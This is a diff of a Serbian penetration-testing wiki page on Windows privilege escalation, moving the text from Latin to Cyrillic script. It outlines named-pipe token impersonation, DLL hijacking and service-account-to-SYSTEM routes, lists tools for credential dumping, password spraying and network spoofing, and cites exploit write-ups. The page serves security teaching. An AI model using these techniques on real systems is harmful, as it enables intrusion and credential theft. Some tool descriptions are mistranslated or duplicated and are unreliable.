-Ako želite da pročitate primer [**prelaska sa visokog integriteta na System pomoću imenovanih cevi, pročitajte ovo**](from-high-integrity-to-system-with-name-pipes.md).
+Meterpreter користи ову технику за ескалацију привилегија у `getsystem`. Техника се састоји од **креирања цеви, а затим креирања или злоупотребе сервиса за уписивање у ту цев**. Затим ће **сервер** који је креирао цев користећи привилегију **`SeImpersonate`** моћи да **имитира токен** клијента цеви (сервиса) и добије привилегије SYSTEM.\
+Ако желите да [**сазнате више о именованим цевима, прочитајте ово**](#named-pipe-client-impersonation).\
+Ако желите да прочитате пример [**преласка са високог нивоа интегритета на System помоћу именованих цеви, прочитајте ово**](from-high-integrity-to-system-with-name-pipes.md).
 
-### Dll hijacking
+### <span class="translation-source-anchor" id="dll-hijacking"></span>Отимање DLL-ова
 
-Ako uspete da **preuzmete kontrolu nad dll datotekom** koju **učitava** **proces** koji se izvršava kao **SYSTEM**, moći ćete da izvršavate proizvoljan kod sa tim privilegijama. Zato je Dll hijacking koristan i za ovu vrstu eskalacije privilegija, a pritom ga je **mnogo lakše izvesti iz procesa sa visokim integritetom**, jer će taj proces imati **dozvole za pisanje** u direktorijume iz kojih se učitavaju dll datoteke.\
-**Ovde možete** [**saznati više o Dll hijacking-u**](dll-hijacking/index.html)**.**
+Ако успете да **отмете DLL** који **учитава** **процес** који се извршава као **SYSTEM** , моћи ћете да извршите произвољан код са тим дозволама. Стога је отимање DLL-ова такође корисно за ову врсту ескалације привилегија, а уз то га је **много лакше извести из процеса са високим нивоом интегритета** , јер такав процес има **дозволе за упис** у фасцикле које се користе за учитавање DLL-ова.\
+**Можете** [**сазнати више о отимању DLL-ова овде**](dll-hijacking/index.html).
 
-### <span class="translation-source-anchor" id="from-administrator-or-network-service-to-system"></span>**Od Administrator ili Network Service do System**
+### <span class="translation-source-anchor" id="from-administrator-or-network-service-to-system"></span>**Од администратора или Network Service до System**
 
 - [https://github.com/sailay1996/RpcSsImpersonator](https://github.com/sailay1996/RpcSsImpersonator)
 - [https://decoder.cloud/2020/05/04/from-network-service-to-system/](https://decoder.cloud/2020/05/04/from-network-service-to-system/)
 - [https://github.com/decoder-it/NetworkServiceExploit](https://github.com/decoder-it/NetworkServiceExploit)
 
-### <span class="translation-source-anchor" id="from-local-service-or-network-service-to-full-privs"></span>Od LOCAL SERVICE ili NETWORK SERVICE do svih privilegija
+### <span class="translation-source-anchor" id="from-local-service-or-network-service-to-full-privs"></span>Од LOCAL SERVICE или NETWORK SERVICE до потпуних привилегија
 
-**Pročitajte:** [**https://github.com/itm4n/FullPowers**](https://github.com/itm4n/FullPowers)
+**Прочитајте:** [**https://github.com/itm4n/FullPowers**](https://github.com/itm4n/FullPowers)
 
-## <span class="translation-source-anchor" id="još-pomoći"></span><span class="translation-source-anchor" id="more-help"></span>Dodatna pomoć
+## <span class="translation-source-anchor" id="more-help"></span>Додатна помоћ
 
-[Statičke impacket binarne datoteke](https://github.com/ropnop/impacket_static_binaries)
+[Статичке извршне датотеке Impacket-а](https://github.com/ropnop/impacket_static_binaries)
 
-## <span class="translation-source-anchor" id="useful-tools"></span>Korisni alati
+## <span class="translation-source-anchor" id="useful-tools"></span>Корисни алати
 
-**Najbolji alat za pronalaženje mogućnosti za lokalnu eskalaciju privilegija u Windows-u:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+**Најбољи алат за проналажење вектора локалне ескалације привилегија у Windows-у:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
-**PS**
+**PowerShell**
 
 [**PrivescCheck**](https://github.com/itm4n/PrivescCheck)\
-[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- Proverava pogrešne konfiguracije i osetljive datoteke (**[**pogledajte ovde**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**). Može biti otkriven.**\
-[**JAWS**](https://github.com/411Hall/JAWS) **-- Proverava neke moguće pogrešne konfiguracije i prikuplja informacije (**[**pogledajte ovde**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**).**\
-[**privesc** ](https://github.com/enjoiz/Privesc)**-- Proverava pogrešne konfiguracije**\
-[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- Izdvaja sačuvane podatke o sesijama iz PuTTY-ja, WinSCP-a, SuperPuTTY-ja, FileZilla-e i RDP-a. Lokalno koristite -Thorough.**\
-[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Izdvaja akreditive iz Credential Manager-a. Može biti otkriven.**\
-[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- Isprobava prikupljene lozinke širom domena**\
-[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh je PowerShell alat za ADIDNS/LLMNR/mDNS spoofing i napade posrednika.**\
-[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- Osnovno Windows nabrajanje za eskalaciju privilegija**\
-[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- Traži poznate ranjivosti za eskalaciju privilegija (ZASTAREO; koristite Watson)\
-[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- Lokalne provere **(potrebna su administratorska prava)**
+[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- Проверава погрешне конфигурације и осетљиве датотеке (**[**погледајте овде**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**). Откривено.**\
+[**JAWS**](https://github.com/411Hall/JAWS) **-- Проверава неке могуће погрешне конфигурације и прикупља информације (**[**погледајте овде**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**).**\
+[**privesc** ](https://github.com/enjoiz/Privesc)**-- Проверава погрешне конфигурације**\
+[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- Извлачи сачуване информације о сесијама из програма PuTTY, WinSCP, SuperPuTTY, FileZilla и RDP. Користите -Thorough локално.**\
+[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Извлачи акредитиве из Credential Manager-а. Откривено.**\
+[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- Проба прикупљених лозинки широм домена**\
+[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh је алатка за лажно представљање ADIDNS/LLMNR/mDNS услуга и нападе типа „човек у средини“, написана у PowerShell-у.**\
+[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- Основно испитивање Windows-а ради проналажења могућности за ескалацију привилегија**\
+[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- Претрага познатих познатих рањивости за ескалацију привилегија (ЗАСТАРЕЛО, заменило га је решење Watson)\
+[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- Локалне провере **(потребна су администраторска права)**
 
-**Exe**
+**Извршне датотеке**
 
-[**Watson**](https://github.com/rasta-mouse/Watson) -- Traži poznate ranjivosti za eskalaciju privilegija (potrebno ga je kompajlirati pomoću VisualStudio-a) ([**unapred kompajlirana verzija**](https://github.com/carlospolop/winPE/tree/master/binaries/watson))\
-[**SeatBelt**](https://github.com/GhostPack/Seatbelt) -- Ispituje host u potrazi za pogrešnim konfiguracijama (više je alat za prikupljanje informacija nego za eskalaciju privilegija) (potrebno ga je kompajlirati) **(**[**unapred kompajlirana verzija**](https://github.com/carlospolop/winPE/tree/master/binaries/seatbelt)**)**\
-[**LaZagne**](https://github.com/AlessandroZ/LaZagne) **-- Izdvaja akreditive iz velikog broja programa (unapred kompajlirana exe datoteka na GitHub-u)**\
-[**SharpUP**](https://github.com/GhostPack/SharpUp) **-- PowerUp portovan na C#**\
-[~~**Beroot**~~](https://github.com/AlessandroZ/BeRoot) **~~**~~ -- Proverava pogrešne konfiguracije (unapred kompajlirana izvršna datoteka na GitHub-u). Ne preporučuje se. Ne radi dobro na Win10.\
-[~~**Windows-Privesc-Check**~~](https://github.com/pentestmonkey/windows-privesc-check) -- Proverava moguće pogrešne konfiguracije (exe datoteka napravljena od Python koda). Ne preporučuje se. Ne radi dobro na Win10.
+[**Watson**](https://github.com/rasta-mouse/Watson) -- Претрага познатих рањивости за ескалацију привилегија (потребно је компајлирати помоћу VisualStudio-а) ([**унапред компајлирана верзија**](https://github.com/carlospolop/winPE/tree/master/binaries/watson))\
+[**SeatBelt**](https://github.com/GhostPack/Seatbelt) -- Испитује систем у потрази за погрешним конфигурацијама (више служи за прикупљање информација него за ескалацију привилегија) (потребно је компајлирати) **(**[**унапред компајлирана верзија**](https://github.com/carlospolop/winPE/tree/master/binaries/seatbelt)**)**\
+[**LaZagne**](https://github.com/AlessandroZ/LaZagne) **-- Извлачи акредитиве из великог броја програма (унапред компајлирана .exe датотека на GitHub-у)**\
+[**SharpUP**](https://github.com/GhostPack/SharpUp) **-- Пренос алатке PowerUp на C#**\
+[~~**Beroot**~~](https://github.com/AlessandroZ/BeRoot) **~~**~~ -- Провера погрешних конфигурација (унапред компајлирана извршна датотека на GitHub-у). Не препоручује се. Не ради добро у Win10.\
+[~~**Windows-Privesc-Check**~~](https://github.com/pentestmonkey/windows-privesc-check) -- Провера могућих погрешних конфигурација (.exe датотека из Python-а). Не препоручује се. Не ради добро у Win10.
 
-**Bat**
+**Бат**
 
-[**winPEASbat** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)-- Alat napravljen na osnovu ove objave (za ispravan rad mu nije potreban accesschk, ali može da ga koristi).
+[**winPEASbat** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)-- Алатка направљена на основу ове објаве (за исправан рад јој није потребан accesschk, али може да га користи).
 
-**Lokalno**
+**Локално**
 
-[**Windows-Exploit-Suggester**](https://github.com/GDSSecurity/Windows-Exploit-Suggester) -- Čita izlaz komande **systeminfo** i preporučuje exploite koji funkcionišu (lokalni Python alat)\
-[**Windows Exploit Suggester Next Generation**](https://github.com/bitsadmin/wesng) -- Čita izlaz komande **systeminfo** i preporučuje exploite koji funkcionišu (lokalni Python alat)
+[**Windows-Exploit-Suggester**](https://github.com/GDSSecurity/Windows-Exploit-Suggester) -- Чита излаз команде **systeminfo** и препоручује експлоите који функционишу (локални Python)\
+[**Windows Exploit Suggester Next Generation**](https://github.com/bitsadmin/wesng) -- Чита излаз команде **systeminfo** и препоручује експлоите који функционишу (локални Python)
 
 **Meterpreter**
 
 _multi/recon/local_exploit_suggestor_
 
-Projekat morate da kompajlirate koristeći odgovarajuću verziju .NET-a ([pogledajte ovo](https://rastamouse.me/2018/09/a-lesson-in-.net-framework-versions/)). Da biste videli koja je verzija .NET-a instalirana na ciljnom hostu, možete da uradite sledeće:
+Пројекат морате компајлирати помоћу одговарајуће верзије .NET-а ([погледајте овде](https://rastamouse.me/2018/09/a-lesson-in-.net-framework-versions/)). Да бисте видели која је верзија .NET-а инсталирана на циљном рачунару, можете да покренете:
 
 ```
 C:\Windows\microsoft.net\framework\v4.0.30319\MSBuild.exe -version #Compile the code with the version given in "Build Engine version" line
@@ -2644,50 +2644,50 @@ C:\Windows\microsoft.net\framework\v4.0.30319\MSBuild.exe -version #Compile the 
 
 
 
-## <span class="translation-source-anchor" id="литература"></span><span class="translation-source-anchor" id="references"></span>Literatura
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Osnove eskalacije privilegija u Windowsu](http://www.fuzzysecurity.com/tutorials/16.html)
-- [2] [Podizanje privilegija iskorišćavanjem slabih dozvola za fascikle](http://www.greyhathacker.net/?p=738)
-- [3] [Eskalacija privilegija u Windowsu – podsetnik](http://it-ovid.blogspot.com/2012/02/windows-privilege-escalation.html)
-- [4] [lpeworkshop – radionica o lokalnoj eskalaciji privilegija u Windowsu i Linuxu](https://github.com/sagishahar/lpeworkshop)
-- [5] [DerbyCon 3.0 – napadi na Windows: AT je novo crno (Rob Fuller i Chris Gates)](https://www.youtube.com/watch?v=_8xJaaQlpBo)
-- [6] [Eskalacija privilegija – Windows – potpuni vodič za OSCP](https://sushant747.gitbooks.io/total-oscp-guide/privilege_escalation_windows.html)
-- [7] [Windows – eskalacija privilegija – PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
-- [8] [Vodič za eskalaciju privilegija u Windowsu](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/)
-- [9] [Kontrolna lista za eskalaciju privilegija u Windowsu](https://github.com/netbiosX/Checklists/blob/master/Windows-Privilege-Escalation.md)
-- [10] [Eskalacija privilegija u Windowsu](https://github.com/frizb/Windows-Privilege-Escalation)
-- [11] [Metode eskalacije privilegija u Windowsu za pentestere](https://pentest.blog/windows-privilege-escalation-methods-for-pentesters/)
-- [12] [0xdf – HTB/VulnLab JobTwo: phishing pomoću Word VBA makroa preko SMTP-a → dešifrovanje hMailServer akreditiva → Veeam CVE-2023-27532 za dobijanje SYSTEM privilegija](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [13] [HTB Reaper: curenje podataka preko formatnog niza + prekoračenje bafera na steku → VirtualAlloc ROP (RCE) i krađa tokena kernela](https://0xdf.gitlab.io/2025/08/26/htb-reaper.html)
-- [14] [Check Point Research – u poteri za Silver Foxom: igra mačke i miša u senkama kernela](https://research.checkpoint.com/2025/silver-fox-apt-vulnerable-drivers/)
-- [15] [Unit 42 – ranjivost privilegovanog sistema datoteka prisutna u SCADA sistemu](https://unit42.paloaltonetworks.com/iconics-suite-cve-2025-0921/)
-- [16] [Alati za testiranje simboličkih veza – upotreba CreateSymlink](https://github.com/googleprojectzero/symboliclink-testing-tools/blob/main/CreateSymlink/CreateSymlink_readme.txt)
+- [1] [Основе ескалације привилегија у Windows-у](http://www.fuzzysecurity.com/tutorials/16.html)
+- [2] [Ескалација привилегија искоришћавањем недовољно строгих дозвола фасцикли](http://www.greyhathacker.net/?p=738)
+- [3] [Ескалација привилегија у Windows-у — подсетник](http://it-ovid.blogspot.com/2012/02/windows-privilege-escalation.html)
+- [4] [lpeworkshop - Radionica o lokalnoj eskalaciji privilegija na Windowsu / Linuxu](https://github.com/sagishahar/lpeworkshop)
+- [5] [DerbyCon 3.0 - Napadi na Windows: AT je nova crna (Rob Fuller i Chris Gates)](https://www.youtube.com/watch?v=_8xJaaQlpBo)
+- [6] [Eskalacija privilegija - Windows - Kompletan OSCP vodič](https://sushant747.gitbooks.io/total-oscp-guide/privilege_escalation_windows.html)
+- [7] [Windows - Eskalacija privilegija - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
+- [8] [Vodič za eskalaciju privilegija na Windowsu](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/)
+- [9] [Kontrolna lista za eskalaciju privilegija na Windowsu](https://github.com/netbiosX/Checklists/blob/master/Windows-Privilege-Escalation.md)
+- [10] [Eskalacija privilegija na Windowsu](https://github.com/frizb/Windows-Privilege-Escalation)
+- [11] [Metode eskalacije privilegija na Windowsu za penetracione testere](https://pentest.blog/windows-privilege-escalation-methods-for-pentesters/)
+- [12] [0xdf – HTB/VulnLab JobTwo: fišing putem Word VBA makroa preko SMTP-a → dešifrovanje hMailServer akreditiva → Veeam CVE-2023-27532 do SYSTEM-a](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
+- [13] [HTB Reaper: curenje format stringa + prepisivanje steka (BOF) → VirtualAlloc ROP (RCE) i krađa tokena kernela](https://0xdf.gitlab.io/2025/08/26/htb-reaper.html)
+- [14] [Check Point Research – U potrazi za Srebrnom lisicom: mačka i miš u senkama kernela](https://research.checkpoint.com/2025/silver-fox-apt-vulnerable-drivers/)
+- [15] [Unit 42 – Ranjivost privilegovanog sistema datoteka prisutna u SCADA sistemu](https://unit42.paloaltonetworks.com/iconics-suite-cve-2025-0921/)
+- [16] [Alati za testiranje simboličkih veza – upotreba alata CreateSymlink](https://github.com/googleprojectzero/symboliclink-testing-tools/blob/main/CreateSymlink/CreateSymlink_readme.txt)
 - [17] [Veza s prošlošću. Zloupotreba simboličkih veza u Windowsu](https://infocon.org/cons/SyScan/SyScan%202015%20Singapore/SyScan%202015%20Singapore%20presentations/SyScan15%20James%20Forshaw%20-%20A%20Link%20to%20the%20Past.pdf)
-- [18] [Zbogom, RegPwn – MDSec](https://www.mdsec.co.uk/2026/03/rip-regpwn/)
-- [19] [RegPwn BOF (port za Cobalt Strike BOF)](https://github.com/Flangvik/RegPwnBOF)
-- [20] [ZDI – Node.js i slepo poverenje: opasno razrešavanje modula u Windowsu](https://www.thezdi.com/blog/2026/4/8/nodejs-trust-falls-dangerous-module-resolution-on-windows)
-- [21] [Node.js moduli: učitavanje iz `node_modules` fascikli](https://nodejs.org/api/modules.html#loading-from-node_modules-folders)
+- [18] [Почивај у миру, RegPwn – MDSec](https://www.mdsec.co.uk/2026/03/rip-regpwn/)
+- [19] [RegPwn BOF (BOF port za Cobalt Strike)](https://github.com/Flangvik/RegPwnBOF)
+- [20] [ZDI - Node.js: poverenje koje izneverava — opasno razrešavanje modula u Windowsu](https://www.thezdi.com/blog/2026/4/8/nodejs-trust-falls-dangerous-module-resolution-on-windows)
+- [21] [Node.js moduli: učitavanje iz fascikli `node_modules`](https://nodejs.org/api/modules.html#loading-from-node_modules-folders)
 - [22] [npm package.json: `optionalDependencies`](https://docs.npmjs.com/cli/v11/configuring-npm/package-json#optionaldependencies)
-- [23] [Process Monitor (Procmon)](https://learn.microsoft.com/en-us/sysinternals/downloads/procmon)
-- [24] [Trail of Bits – rešeni izazovi sa C/C++ kontrolne liste](https://blog.trailofbits.com/2026/05/05/c/c-checklist-challenges-solved/)
-- [25] [Microsoft Learn – funkcija RtlQueryRegistryValues](https://learn.microsoft.com/en-us/windows-hardware/drivers/ddi/wdm/nf-wdm-rtlqueryregistryvalues)
-- [26] [PowerShell Gallery – NtObjectManager](https://www.powershellgallery.com/packages/NtObjectManager/2.0.1)
-- [27] [sec-zone – CVE-2026-36213](https://github.com/sec-zone/CVE-2026-36213)
-- [28] [sec-zone – preuzimanje kontrole nad binarnim datotekama servisa](https://github.com/sec-zone/Hijack-service-binaries)
-- [29] [Pwn2Own uz Microslop: povezivanje uslova trke u CLDFLT-u i DirectX kernelu za lokalnu eskalaciju privilegija u Windowsu](https://dungnm.hashnode.dev/pwn2own-with-microslop)
-- [30] [Jedan I/O prsten da vlada svima: eksploatacioni primitiv za potpuno čitanje i pisanje u Windowsu 11](https://windows-internals.com/one-i-o-ring-to-rule-them-all-a-full-read-write-exploit-primitive-on-windows-11/)
+- [23] [Nadzor procesa (Procmon)](https://learn.microsoft.com/en-us/sysinternals/downloads/procmon)
+- [24] [Trail of Bits - Rešeni izazovi kontrolne liste za C/C++](https://blog.trailofbits.com/2026/05/05/c/c-checklist-challenges-solved/)
+- [25] [Microsoft Learn - Funkcija RtlQueryRegistryValues](https://learn.microsoft.com/en-us/windows-hardware/drivers/ddi/wdm/nf-wdm-rtlqueryregistryvalues)
+- [26] [PowerShell галерија – NtObjectManager](https://www.powershellgallery.com/packages/NtObjectManager/2.0.1)
+- [27] [Безбедносна зона - CVE-2026-36213](https://github.com/sec-zone/CVE-2026-36213)
+- [28] [sec-zone - Otmica binarnih datoteka servisa](https://github.com/sec-zone/Hijack-service-binaries)
+- [29] [Pwn2Own sa Microslop-om: povezivanje CLDFLT-a i uslova utrke u DirectX jezgru za eskalaciju privilegija u Windowsu](https://dungnm.hashnode.dev/pwn2own-with-microslop)
+- [30] [Jedan I/O Ring da vlada svima: potpuna primitiva za eksploataciju čitanja/pisanja u Windowsu 11](https://windows-internals.com/one-i-o-ring-to-rule-them-all-a-full-read-write-exploit-primitive-on-windows-11/)
 - [31] [Zloupotreba proizvoljnog brisanja datoteka za eskalaciju privilegija i drugi sjajni trikovi](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks)
-- [32] [thezdi/PoC – kod eksploita FilesystemEoPs](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs)
+- [32] [thezdi/PoC – eksploatacioni kod za FilesystemEoPs](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs)
 - [33] [GoSecure – napadi na WSUS, 2. deo: CVE-2020-1013, jednodnevna ranjivost za lokalnu eskalaciju privilegija u Windowsu 10](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/)
-- [34] [Windows 7: istraživanje Credential Managera i Windows Vaulta](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)
+- [34] [Windows 7: istraživanje Menadžera akreditiva i Windows trezora](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)
 - [35] [jas502n – PoC za CVE-2019-1388](https://github.com/jas502n/CVE-2019-1388)
-- [36] [research.nccgroup.com – Kerberos ograničena delegacija zasnovana na resursima: kada promena slike dovede do eskalacije privilegija](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation)
+- [36] [research.nccgroup.com – Delegiranje zasnovano na resursima Kerberos-a sa ograničenjima: kada promena slike dovede do eskalacije privilegija](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation)
 - [37] [blog.ropnop.com – izdvajanje privatnih SSH ključeva iz SSH agenta u Windowsu 10](https://blog.ropnop.com/extracting-ssh-private-keys-from-windows-10-ssh-agent)
-- [38] [SpecterOps – pretvaranje poslovnih servera za ažuriranje u fabrike zadnjih vrata (0_o) – 1. deo](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-1/)
-- [39] [SpecterOps – pretvaranje poslovnih servera za ažuriranje u fabrike zadnjih vrata (0_o) – 2. deo](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-2/)
+- [38] [SpecterOps – pretvaranje serverske infrastrukture za ažuriranja u fabrikе za pravljenje zadnjih vrata (0_o) – 1. deo](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-1/)
+- [39] [SpecterOps – pretvaranje serverske infrastrukture za ažuriranja u fabrike za pravljenje zadnjih vrata (0_o) – 2. deo](https://specterops.io/blog/2026/08/05/turning-enterprise-update-servers-into-backdoor-factories-part-2/)
 - [40] [bagelByt3s – NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious)
-- [41] [Exodus Intelligence – eskalacija privilegija brisanjem fascikle Windows Installera](https://blog.exodusintel.com/2026/07/06/microsoft-windows-installer-folder-delete-privilege-escalation/)
+- [41] [Exodus Intelligence – eskalacija privilegija brisanjem fascikle programa Microsoft Windows Installer](https://blog.exodusintel.com/2026/07/06/microsoft-windows-installer-folder-delete-privilege-escalation/)
 - [42] [Microsoft Security Response Center – CVE-2025-27727](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-27727)
-- [43] [MDSec – potpuno prisećanje: vraćanje sopstvenim tragom do NT AUTHORITY\SYSTEM](https://www.mdsec.co.uk/2026/02/total-recall-retracing-your-steps-back-to-nt-authoritysystem/)
-- [44] [NCC Group – bezbednosno obaveštenje o eskalaciji privilegija preko pomeraja u deljenoj memoriji Windows MIDI Services](https://nccgroup.com/research/technical-advisory-microsoft-windows-midi-service-module-escalation-of-privileges-cve-2026-62688)
+- [43] [MDSec – Total Recall: vraćanje koracima do NT AUTHORITY\SYSTEM](https://www.mdsec.co.uk/2026/02/total-recall-retracing-your-steps-back-to-nt-authoritysystem/)
+- [44] [NCC Group – bezbednosno upozorenje o eskalaciji privilegija putem pomeraja u deljenoj memoriji Windows MIDI Services](https://nccgroup.com/research/technical-advisory-microsoft-windows-midi-service-module-escalation-of-privileges-cve-2026-62688)
 {{#include ../../banners/hacktricks-training.md}}
